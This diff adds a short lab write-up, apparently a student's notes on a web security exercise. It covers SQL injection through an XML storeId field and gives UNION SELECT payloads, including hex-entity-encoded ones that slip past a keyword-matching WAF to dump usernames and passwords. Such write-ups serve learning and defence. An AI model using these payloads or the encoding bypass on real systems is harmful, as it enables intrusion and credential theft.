@@ -1,0 +1,16 @@
+## Lab: SQL injection with filter bypass via XML encoding
+
+- **Vulnerability:** SQL injection in the stock check feature — results returned directly in the response
+- **Payload:**
+  - <storeId>1+1</storeId>
+  - <storeId>UNION SELECT NULL</storeId>
+  - <storeId><@hex_entities>1UNION SELECT NULL</@hex_entities></storeId>
+  - <storeId><@hex_entities>1 UNION SELECT username || '~' || password FROM users</@hex_entities></storeId>
+- **What I did:** Confirmed injection point via XML inout evaluation, got blocked by WAF(Web Application Firewall)
+   on plain UNION SELECT, used Hackventor to hex-encode the payload, bypassed WAF, found single usable column,
+   concatenated username/password with ~ separator
+- **Why it worked:** WAF pattern-matches plaintext SQL keywords; hex entity encoding hides keywords from the filter
+   while the server still decodes and executes valid SQL
+- **Key concept:** XML-based injection points can be obfuscated using XML entity encoding to bypass keyword-based WAFs
+- **Real world relevance:** Any input format (XML, JSON, headers) processed into SQL is a potential injection point;
+   WAF bypass via encoding is a standard real world technique
